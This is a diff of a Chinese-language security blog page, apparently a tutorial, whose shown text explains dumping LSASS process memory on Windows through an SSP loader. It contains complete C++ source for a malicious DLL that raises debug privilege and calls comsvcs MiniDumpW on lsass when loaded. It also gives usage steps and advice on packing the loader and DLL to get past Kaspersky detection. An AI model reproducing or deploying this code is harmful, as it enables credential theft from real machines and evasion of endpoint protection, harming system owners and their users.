@@ -13,7 +13,7 @@
   <meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
 
   
-    <meta name="keywords" content="内网渗透,免杀,免杀," />
+    <meta name="keywords" content="免杀对抗,免杀," />
   
 
   <script>
@@ -235,8 +235,8 @@
     
       <span>
         分类 : 
-          <a href="/categories/%E5%86%85%E7%BD%91%E6%B8%97%E9%80%8F/">
-            内网渗透
+          <a href="/categories/%E5%85%8D%E6%9D%80%E5%AF%B9%E6%8A%97/">
+            免杀对抗
           </a>
       </span>
     
@@ -260,10 +260,10 @@
 <p>对这三个文件进行编译，我本地使用的编译器是viusal studio 2022</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">最好是创建一个新的控制台项目，然后分别创建对应下载回来的三个文件名，复制对应的内容。</span><br><span class="line">注意：</span><br><span class="line">1. 我这里编译时选择的是release x64 版，编译debug调试版会运行不稳定，会出现如下的问题</span><br><span class="line">2.在新建的项目属性中修改编码为多字节字符集，不然会在编译期间出现错误，不能识别部分代码</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/044/image-20220104140712000.png" alt="image-20220104140712000"></p>
+<p><img src="/images/notes/042/image-20220104140712000.png" alt="image-20220104140712000"></p>
 <p>release x64版</p>
-<p><img src="/images/notes/044/image-20220104140712001.png" alt="image-20220104140712001"></p>
-<p><img src="/images/notes/044/image-20220104140712002.png" alt="image-20220104140712002"></p>
+<p><img src="/images/notes/042/image-20220104140712001.png" alt="image-20220104140712001"></p>
+<p><img src="/images/notes/042/image-20220104140712002.png" alt="image-20220104140712002"></p>
 <p>编译生成后可得到ssp加载器<br>2.编译恶意 dll，自动获取lsass进程id，dump内存<br>恶意dll代码</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br></pre></td><td class="code"><pre><span class="line">#include &lt;cstdio&gt;</span><br><span class="line">#include &lt;windows.h&gt;</span><br><span class="line">#include &lt;DbgHelp.h&gt;</span><br><span class="line">#include &lt;iostream&gt;</span><br><span class="line">#include &lt;TlHelp32.h&gt;</span><br><span class="line">#pragma comment(lib,&quot;Dbghelp.lib&quot;)</span><br><span class="line">typedef HRESULT(WINAPI* _MiniDumpW)(</span><br><span class="line">    DWORD arg1, DWORD arg2, PWCHAR cmdline);</span><br><span class="line"></span><br><span class="line">typedef NTSTATUS(WINAPI* _RtlAdjustPrivilege)(</span><br><span class="line">    ULONG Privilege, BOOL Enable,</span><br><span class="line">    BOOL CurrentThread, PULONG Enabled);</span><br><span class="line"></span><br><span class="line">int dump() &#123;</span><br><span class="line"></span><br><span class="line">    HRESULT             hr;</span><br><span class="line">    _MiniDumpW          MiniDumpW;</span><br><span class="line">    _RtlAdjustPrivilege RtlAdjustPrivilege;</span><br><span class="line">    ULONG               t;</span><br><span class="line"></span><br><span class="line">    MiniDumpW = (_MiniDumpW)GetProcAddress(</span><br><span class="line">        LoadLibrary(L&quot;comsvcs.dll&quot;), &quot;MiniDumpW&quot;);</span><br><span class="line"></span><br><span class="line">    RtlAdjustPrivilege = (_RtlAdjustPrivilege)GetProcAddress(</span><br><span class="line">        GetModuleHandle(L&quot;ntdll&quot;), &quot;RtlAdjustPrivilege&quot;);</span><br><span class="line"></span><br><span class="line">    if (MiniDumpW == NULL) &#123;</span><br><span class="line"></span><br><span class="line">        return 0;</span><br><span class="line">    &#125;</span><br><span class="line">    // try enable debug privilege</span><br><span class="line">    RtlAdjustPrivilege(20, TRUE, FALSE, &amp;t);</span><br><span class="line"></span><br><span class="line">    wchar_t  ws[100];</span><br><span class="line">    swprintf(ws, 100, L&quot;%hs&quot;, &quot;784 c:\\1.bin full&quot;); //784是lsass进程的pid号  &quot;&lt;pid&gt; &lt;dump.bin&gt; full&quot; </span><br><span class="line"></span><br><span class="line">    MiniDumpW(0, 0, ws);</span><br><span class="line">	return 0;</span><br><span class="line"></span><br><span class="line">&#125;</span><br><span class="line">BOOL APIENTRY DllMain(HMODULE hModule, DWORD  ul_reason_for_call, LPVOID lpReserved) &#123;</span><br><span class="line">	switch (ul_reason_for_call) &#123;</span><br><span class="line">	case DLL_PROCESS_ATTACH:</span><br><span class="line">		dump();</span><br><span class="line">		break;</span><br><span class="line">	case DLL_THREAD_ATTACH:</span><br><span class="line">	case DLL_THREAD_DETACH:</span><br><span class="line">	case DLL_PROCESS_DETACH:</span><br><span class="line">		break;</span><br><span class="line">	&#125;</span><br><span class="line">	return TRUE;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
 
@@ -275,8 +275,8 @@
 <p>使用方法：</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">ssp.exe + dll的绝对路径，执行成功后会在C盘根目录生成一个1.bin文件</span><br><span class="line">测试在有些windows版本会执行报错，提示缺少vcruntime140.dll 文件，需要上传vcruntime140.dll文件到C:\windows\system32\目录下，再次执行即可</span><br></pre></td></tr></table></figure>
 
-<p><img src="/images/notes/044/image-20220104140712003.png" alt="image-20220104140712003"></p>
-<p><img src="/images/notes/044/image-20220104140712004.png" alt="image-20220104140712004"></p>
+<p><img src="/images/notes/042/image-20220104140712003.png" alt="image-20220104140712003"></p>
+<p><img src="/images/notes/042/image-20220104140712004.png" alt="image-20220104140712004"></p>
 <p>由于ssp.exe文件的特征应该已经被卡巴斯基收录了，在没有对ssp.exe 进行免杀处理，在上传到卡巴斯基的主机上会直接被杀掉的。进行免杀即可</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">测试中（win 2008）：</span><br><span class="line">在对ssp.exe 与 dll 加壳免杀后，可以绕过卡巴斯基dump lsass内存，但是会在dump成功后的一分钟之后目标主机自动重启，应该是加壳之后不稳定。（慎用,dll加壳影响自动重启，dll不被杀情况下使用不加壳的）</span><br></pre></td></tr></table></figure>
 
